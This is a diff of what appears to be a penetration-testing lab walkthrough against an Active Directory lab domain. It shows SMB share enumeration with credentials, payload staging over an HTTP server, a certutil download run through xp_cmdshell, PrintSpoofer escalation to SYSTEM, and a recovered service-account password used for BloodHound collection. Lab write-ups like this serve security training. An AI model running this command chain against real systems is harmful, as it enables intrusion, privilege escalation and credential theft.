@@ -506,7 +506,8 @@ SMB         172.16.7.3      445    DC01             SYSVOL          READ        
 
 ```
 
-Reading the 
+Reading the `web.config` disclosed:
+
 ```
 smbmap -u br086 -p Welcome1 -H 172.16.7.3 -R "Department Shares"                                                                                                                                                                      
 [+] IP: 172.16.7.3:445  Name: inlanefreight.local                               
@@ -762,7 +763,7 @@ On kali:
  python3 -m http.server 8000
 ```
 
-Downloaded the two files required for printspoofer to work:
+Downloaded the two files required for printspoofer to work (python3 -m http.server 8000 on kali):
 
 ```
 wget http://10.10.15.242:8000/PrintSpoofer64.exe
@@ -801,6 +802,8 @@ Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
 172.16.7.60 - - [30/Nov/2026 09:03:58] "GET /nc64.exe HTTP/1.1" 200 -
 
 ```
+
+Downloading:
 
 ```
 SQL> exec xp_cmdshell 'certutil.exe -urlcache -split -f http://172.16.7.240:8000/PrintSpoofer64.exe c:\users\public\PrintSpoofer64.exe'
@@ -870,6 +873,8 @@ nt authority\system
 C:\Windows\system32>
 
 ```
+
+Enumerating local users:
 
 ```
 C:\Windows\system32>dir c:\users
@@ -982,6 +987,9 @@ mssqlsvc:Sup3rS3cur3maY5ql$3rverE
 sudo bloodhound-ce-python -u 'mssqlsvc' -p 'Sup3rS3cur3maY5ql$3rverE' -ns 172.16.7.3 -d inlanefreight.local -c all --zip
 
 ```
+
+mssqlsvc is a local admin on MS01
+
 
 ```
 $wget http://10.10.15.242:8000/Inveigh.ps1 
